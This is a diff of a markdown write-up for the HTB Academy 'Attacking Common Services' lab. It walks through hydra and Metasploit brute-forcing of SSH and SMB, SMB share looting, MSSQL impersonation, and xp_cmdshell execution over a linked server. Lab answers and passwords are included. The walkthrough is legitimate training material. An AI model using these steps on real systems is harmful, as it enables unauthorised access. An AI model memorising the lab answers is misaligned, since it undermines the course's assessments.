-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 
-Lets enter it, see what's inside and get it:
+Let's enter it, see what's inside and get it:
 
 We've downloaded from the ftp server 'mynotes.txt'.
-Lets open the 'mynotes.txt' file see what's inside:
+Let's open the 'mynotes.txt' file see what's inside:
 
 We can use 'simon' username and the mynotes.txt as password list to attempt
 to bruteforce the ssh service, also found on the nmap scan
@@ -857,28 +872,28 @@ hydra -l simon -P mynotes.txt ssh://<target-IP>
 We found a password – the credentials are 'simon:8Ns8j1b!23hs4921smHzwn'
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-common-services/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-common-services/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-common-services/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
-Lets ssh login to the target machine using the obtained credentials:
+Let's ssh login to the target machine using the obtained credentials:
 ```bash
 ssh simon@<target-IP>
 then enter the password:
 ```
 
-We are in. lets see what's is in the home's directoy, and take the flag in it:
+We are in. let's see what's is in the home's directory, and take the flag in it:
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-common-services/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-common-services/p034_02.jpg)
-*_Figure 34.2 — Lab execution and output verification (Page 34)_*
+*Figure 34.2 — Lab execution and output verification (Page 34)*
 
 
 ### Attacking Common Services - Hard
@@ -890,7 +905,7 @@ We are in. lets see what's is in the home's directoy, and take the flag in it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets start by nmap scan the server:
+let's start by nmap scan the server:
 ```bash
 nmap <target-IP>
 ```
@@ -898,7 +913,7 @@ nmap <target-IP>
 
 We have smb service running, on the windows machine.
 
-As we are told in the question to look for the user simon – lets use Metasploit
+As we are told in the question to look for the user simon – let's use Metasploit
 to bruteforce the user simon, along with the resources bag password list:
 
 ```bash
@@ -915,12 +930,12 @@ set STOP_ON_SUCCESS true
 ```
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/attacking-common-services/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 
 Credentials found: 'simon:liverpool'
 
-Lets see what shares simon can access:
+Let's see what shares simon can access:
 ```bash
 crackmapexec smb <target-IP> -u simon -p liverpool --shares
 ```
@@ -937,20 +952,23 @@ smbclient -U simon \\\\<target-IP>\\home
 ```
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-common-services/p036_01.png)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-common-services/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-common-services/p036_03.jpg)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 
 There are numerous directories to search, it might be tedious with the smb CLI.
 
 So instead we will mount the share to the pwnbox, for more convenient
 interface:
+
+```bash
 mkdir imported_data
+```
 
 ```bash
 sudo mount -t cifs //<target-IP>/"home" imported_data -o
@@ -958,9 +976,9 @@ username=simon,password=liverpool
 ```
 
 
-The share's was sucsessfully mounuted to 'imported_data' directory.
+The share's was successfully mounted to 'imported_data' directory.
 
-Lets look for all txt files within the directory:
+Let's look for all txt files within the directory:
 ```bash
 find imported_data/ -type f -name *.txt 2>/dev/null
 ```
@@ -969,13 +987,13 @@ find imported_data/ -type f -name *.txt 2>/dev/null
 We can easily observe that Simon txt file is 'random.txt'.
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-common-services/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-common-services/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-common-services/p037_03.jpg)
-*_Figure 37.3 — Lab execution and output verification (Page 37)_*
+*Figure 37.3 — Lab execution and output verification (Page 37)*
 
 
 > **Lab Question (Page 38)**: Enumerate the target and find a password for the user Fiona. What is her password?
@@ -987,7 +1005,7 @@ We can easily observe that Simon txt file is 'random.txt'.
 
 in the last screenshot in the previous question we can also see
 'creds.txt' belonging to Fiona.
-Lets check its content:
+Let's check its content:
 ```bash
 cat imported_data/IT/Fiona/creds.txt
 ```
@@ -1005,10 +1023,10 @@ hydra -l fiona -P imported_data/IT/Fiona/creds.txt
 The credentials are 'fiona:48Ns72!bns74@S84NNNSl'
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-common-services/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-common-services/p038_02.jpg)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 
 > **Lab Question (Page 39)**: Once logged in, what other user can we compromise to gain admin privileges?
@@ -1018,7 +1036,7 @@ The credentials are 'fiona:48Ns72!bns74@S84NNNSl'
 
 #### Technical Methodology & Exploit Execution:
 
-lets MSSQL login to fiona's user with the obtained credentials:
+let's MSSQL login to fiona's user with the obtained credentials:
 `mssqlclient.py -p 1433 fiona@<target-IP> -windows-auth`
 
 
@@ -1032,10 +1050,10 @@ b.principal_id WHERE a.permission_name = 'IMPERSONATE';
 In addition to simon – we can also impersonate john.
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/attacking-common-services/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.2 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/attacking-common-services/p039_02.jpg)
-*_Figure 39.2 — Lab execution and output verification (Page 39)_*
+*Figure 39.2 — Lab execution and output verification (Page 39)*
 
 
 > **Lab Question (Page 40)**: Submit the contents of the flag.txt file on the Administrator Desktop.
@@ -1046,29 +1064,29 @@ In addition to simon – we can also impersonate john.
 #### Technical Methodology & Exploit Execution:
 
 in the previous question we established we can impersonate john.
-Lets use it and impersonate him:
+Let's use it and impersonate him:
 EXECUTE AS LOGIN = 'john';
 
 
 Now, going back the txt files extracted from the SMB server, one of them was
-this file: 'imported_data/IT/John/information.txt'. lets read its content:
+this file: 'imported_data/IT/John/information.txt'. let's read its content:
 ```bash
 cat imported_data/IT/John/information.txt
 ```
 
 
 The file's content indicates the existence of a local linked server.
-Lets investigate it in the mssql john user CLI:
+Let's investigate it in the mssql john user CLI:
 SELECT srvname, isremote FROM sysservers
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-common-services/p040_01.png)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-common-services/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.3 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-common-services/p040_03.png)
-*_Figure 40.3 — Lab execution and output verification (Page 40)_*
+*Figure 40.3 — Lab execution and output verification (Page 40)*
 
 
 There are 2 servers, the value '0' for 'isremote' indicates linked local server.
@@ -1091,17 +1109,17 @@ C:\Users\Administrator\Desktop\flag.txt''') AT
 Those commands basically execute the
 
 Commands with the 'xp_cmdshell', but with the use of the local linked server in
-order to bypass the restricaions, and execute cmd commands (note, they will
+order to bypass the restrictions, and execute cmd commands (note, they will
 not work with fiona, as that user doesn't has the permissions to do so. It has to
 be run with john user.
 The command will enable the 'xp_cmdshell', and then use the 'xp_cmdshell' to
 get the flag from the administrator's flag:
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-common-services/p041_01.png)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-common-services/p041_02.jpg)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 
 ---
